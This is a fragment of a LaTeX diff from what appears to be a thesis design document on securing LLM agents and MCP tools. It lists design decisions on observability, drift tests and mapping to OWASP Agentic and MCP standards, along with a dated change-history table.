+D-14 & 4--5 & Observability (M5) & JSON logs only; JSON + OpenTelemetry & JSON + OTel $\rightarrow$ Collector $\rightarrow$ Jaeger & End-to-end traceability; gives per-module timings & Proposed \\
+D-15 & 4 & Drift tests (M1) & Hash only; z-score; Jaccard; KL; CUSUM & SHA-256 + z-score + Jaccard + new-domain; KL/CUSUM stretch & Catches silent logic changes; cheap & Proposed \\
+D-16 & 1 & Standards mapping & LLM Top 10 only; Agentic Top 10; MCP Top 10 & Agentic 2026 (ASI01--04) + MCP Top 10; LLM Top 10 supplementary & Matches 2026 industry practice & Proposed \\
+\bottomrule
+\end{longtable}
+}
+
+\subsection*{Change history}
+{\small
+\begin{tabularx}{\linewidth}{@{}p{2.0cm}p{1.6cm}LL@{}}
+\toprule
+\textbf{Date} & \textbf{ID} & \textbf{Change} & \textbf{Reason}\\
+\midrule
+2026-12-06 & D-05 & 60/40 random split $\rightarrow$ template-disjoint + family-held-out & Prevent paraphrase leakage into M4 test set \\
+2026-12-06 & D-06 & Granularity fixed to value-level; session-level kept as ablation & Avoid utility collapse; make boundary explicit \\
+2026-12-06 & D-03, D-11 & Pareto-frontier positioning; MCPSecBench added & Stronger thesis claim; MCP-specific evaluation \\
+2026-12-06 & D-12--D-16 & Added OPA/Rego, async pipeline, OTel, drift tests, OWASP Agentic mapping & Revision 2 upgrade \\
+ & & & \\[6pt]
+\bottomrule
+\end{tabularx}
+}
+
+\end{document}
